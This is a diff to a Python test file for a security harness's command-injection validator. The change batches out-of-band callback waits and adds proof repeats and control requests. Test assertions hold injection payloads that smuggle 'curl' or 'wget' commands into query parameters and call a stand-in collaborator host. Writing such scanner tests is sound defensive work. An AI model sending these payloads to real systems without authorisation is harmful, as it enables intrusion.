@@ -1,8 +1,8 @@
 """Ticket E3: the command-injection out-of-band phase waits once, not once per payload.
 
 Every out-of-band payload is sent first (one token each), then a single
-`wait_for_any(tokens)` watches for a callback. A hit proves the payload that carried
-the hit token, and the proof exchanges are built from THAT payload's (loc, param).
+`wait_for_any(tokens)` watches for a callback. A hit names the payload that carried
+the hit token, its closing repeats (test_call_proof.py) prove it, and the proof exchanges are built from THAT payload's (loc, param).
 
 Caller-level: every test drives CommandInjectionValidator.validate(). The fake
 collaborator records the order of calls; the transport is either the stand-in used by
@@ -31,7 +31,9 @@ from harness.test_confirmation_soundness_rve import _finding, _verdicts
 from harness.test_default_history_caller import _exchange
 from harness.test_proof_artifacts import _ProofCallerBase, _Target, _sent_text as _sent_text_raw
 from harness.testing_fixtures.sent_probe import CountingResponder
+from harness.testing_fixtures.value_engines import called_by_a_shell
 from harness.validators import command_injection_validator as cmdi
+from harness.validators.call_proof import WRITE_CALL_REPEATS
 from harness.validators.command_injection_validator import CommandInjectionValidator
 from harness.testing_fixtures.fake_run import enclosed_case, use_policy
 
@@ -54,7 +56,9 @@ def _f():
 
 class _FakeCollab:
     """Records the order of calls. `hit_at` is the 1-based index of the token that
-    the batched wait reports as called back (None: no callback ever arrives)."""
+    the batched wait reports as called back (None: no callback ever arrives). The closing
+    repeats that follow a hit are answered as a target with a shell would: `received` holds
+    what it was sent, and only an address a shell starts a fetch of was called."""
 
     def __init__(self, events=None, hit_at=None):
         self.events = events if events is not None else []
@@ -62,6 +66,11 @@ class _FakeCollab:
         self.hit_at = hit_at
         self.wait_for_any_calls = []
         self.wait_for_hit_calls = []
+        self.received = []
+
+    def ran(self, tokens):
+        called = {u for text in self.received for u in called_by_a_shell(text)}
+        return next((t for t in tokens if self.url(t) in called), None)
 
     def token(self):
         self.tokens.append(f"oob{len(self.tokens) + 1}")
@@ -73,8 +82,10 @@ class _FakeCollab:
     async def wait_for_any(self, tokens, timeout=6.0):
         self.events.append("wait")
         self.wait_for_any_calls.append((list(tokens), timeout))
-        if self.hit_at:
+        if self.hit_at and len(self.wait_for_any_calls) == 1:
             return list(tokens)[self.hit_at - 1]
+        if self.hit_at:
+            return self.ran(tokens)
         await asyncio.sleep(timeout)      # a real listener waits out its window
         return None
 
@@ -101,6 +112,7 @@ class _LegacyCollab:
         self.hit_token = hit_token
         self.wait_each = wait_each
         self.waits = []
+        self.received = []
 
     def token(self):
         self.n += 1
@@ -113,7 +125,8 @@ class _LegacyCollab:
         self.waits.append((token, timeout))
         if self.wait_each is not None:
             await asyncio.sleep(min(timeout, self.wait_each))
-        return token == self.hit_token
+        called = {u for text in self.received for u in called_by_a_shell(text)}
+        return token == self.hit_token or (int(token[3:]) > 2 * _TEMPLATES and self.url(token) in called)
 
 
 class _StoppedCollab(_FakeCollab):
@@ -153,9 +166,11 @@ class _Wire:
         self.events = events
         self.on_oob = on_oob
         self.oob_payloads = []
+        self.received = []
 
     async def __call__(self, client, method, url, content=None, headers=None, **kw):
         sent = unquote(f"{url} {content or ''}")
+        self.received.append(sent)
         if "curl" in sent or "wget" in sent:
             self.events.append("oob")
             self.oob_payloads.append(sent)
@@ -181,6 +196,8 @@ class _GateAllowsMutating(_RunCase, unittest.TestCase):
     def _validate(self, collab, wire, *, timeout=0.2, templates=None):
         validator = self.leg(CommandInjectionValidator(allowed_hosts=[self.HOST], timeout=timeout,
                                               collaborator=collab))
+        if hasattr(collab, "received"):
+            wire.received = collab.received
         responder = CountingResponder(wire)
         patches = [patch("httpx.AsyncClient.request", responder)]
         if templates is not None:
@@ -238,7 +255,10 @@ class BatchedWaitTests(_GateAllowsMutating):
         self.assertTrue(result.confirmed)
         self.assertIn("'host'", result.summary)             # the third payload is on the first parameter
         self.assertIn("|curl -s <collaborator>", result.evidence)   # ...and is the third template
-        self.assertEqual(len(collab.wait_for_any_calls), 1)
+        # One wait for every payload; the ones after it are the closing repeats' own addresses.
+        self.assertEqual(collab.wait_for_any_calls[0][0], collab.tokens[:2 * _TEMPLATES])
+        self.assertEqual(len(collab.tokens), 2 * _TEMPLATES + 2 * WRITE_CALL_REPEATS)
+        self.assertFalse(set(collab.tokens[:2 * _TEMPLATES]) & {t for w, _ in collab.wait_for_any_calls[1:] for t in w})
         self.assertEqual(collab.wait_for_hit_calls, [])
 
     def test_a_listener_with_only_wait_for_hit_falls_back_within_one_deadline(self):
@@ -247,7 +267,8 @@ class BatchedWaitTests(_GateAllowsMutating):
         result = self._validate(legacy, _Wire(events))
         self.assertEqual(result.status, "confirmed", result.summary)
         # Per-token polling stopped at the hit token.
-        self.assertEqual([t for t, _ in legacy.waits], ["oob1", "oob2", "oob3"])
+        self.assertEqual([t for t, _ in legacy.waits][:3], ["oob1", "oob2", "oob3"])
+        self.assertFalse([t for t, _ in legacy.waits[3:] if int(t[3:]) <= 2 * _TEMPLATES])
 
     def test_fallback_total_wait_stays_inside_the_timeout(self):
         legacy = _LegacyCollab(hit_token=None, wait_each=10)   # each wait would use its whole slice
@@ -276,7 +297,6 @@ class RefusedMidBatchTests(_GateAllowsMutating):
         collab = _FakeCollab(events, hit_at=1)
         result = self._validate(collab, _RefuseThirdOob(events))
         self.assertEqual(result.status, "confirmed", result.summary)
-        self.assertEqual(len(collab.wait_for_any_calls), 1)
         self.assertEqual(len(collab.wait_for_any_calls[0][0]), 2, "waits on the delivered payloads only")
 
     def test_without_a_callback_the_refusal_leaves_the_check_incomplete(self):
@@ -299,7 +319,10 @@ class HitProofTests(_RunProofBase):
     request, all distinct and resolvable."""
 
     def _run(self, collab):
-        target = _Target(lambda method, path, headers, body: (200, '{"output": "pinged"}'))
+        def answer(method, path, headers, body):
+            collab.received.append(unquote(path.replace("+", " ")))
+            return 200, '{"output": "pinged"}'
+        target = _Target(answer)
         self.addCleanup(target.close)
         url = target.origin + "/stock?host=127.0.0.1&note=x"
         validator = CommandInjectionValidator(allowed_hosts=list(self.HOSTS), timeout=5.0,
@@ -321,9 +344,9 @@ class HitProofTests(_RunProofBase):
         self.assertRegex(attack, r"host=\|curl -s http://collab\.test/oob3")
         self.assertIn("note=x", attack)
         self.assertNotIn("oob4", attack)
-        # Control: the SAME parameter given a marker with no shell syntax.
-        self.assertRegex(control, r"host=HV[0-9a-f]{6}")
-        self.assertNotIn("collab.test", control)
+        # Control: the SAME parameter given an address of its own with no shell syntax.
+        self.assertRegex(control, r"host=,curl -s http://collab\.test/oob\d+")
+        self.assertNotIn("collab.test/oob3 ", control + " ")
         self.assertIn("note=x", control)
         # Baseline: the request as captured.
         self.assertIn("host=127.0.0.1", baseline)
@@ -350,7 +373,7 @@ class HitProofTests(_RunProofBase):
         self.assertRegex(attack, rf"note=;wget -qO- http://collab\.test/oob{_TEMPLATES + 2}")
         self.assertIn("host=127.0.0.1", attack)
         control = _sent_text(proof, proof["control_artifact_ids"][0])
-        self.assertRegex(control, r"note=HV[0-9a-f]{6}")
+        self.assertRegex(control, r"note=,wget -qO- http://collab\.test/oob\d+")
         self.assertIn("host=127.0.0.1", control)
 
 
@@ -429,7 +452,7 @@ class RealListenerTests(_GateAllowsMutating):
 
         async def run_shell(sent):
             count["n"] += 1
-            if count["n"] == which:
+            if count["n"] == which or (count["n"] > 2 * _TEMPLATES and called_by_a_shell(sent)):
                 callback = re.search(r"http://127\.0\.0\.1:\d+/oob[0-9a-f]+", sent).group(0)
                 await asyncio.to_thread(urllib.request.urlopen, callback, None, 2)
         return _Wire(events, on_oob=run_shell)
@@ -441,7 +464,9 @@ class RealListenerTests(_GateAllowsMutating):
                         "the fixture must model the unpreflighted production default")
         result = self._validate(self.listener, wire, timeout=2)
         self.assertEqual(result.status, "confirmed", result.summary)
-        self.assertEqual(len(wire.oob_payloads), 2 * _TEMPLATES, "all payloads sent before the wait")
+        self.assertEqual(len(wire.oob_payloads), 2 * _TEMPLATES + 2 * WRITE_CALL_REPEATS)
+        self.assertEqual(len([p for p in wire.oob_payloads[:2 * _TEMPLATES] if called_by_a_shell(p)]), 2 * _TEMPLATES,
+                         "all payloads sent before the wait")
 
     def test_real_listener_waits_once_for_six_payloads(self):
         events = []
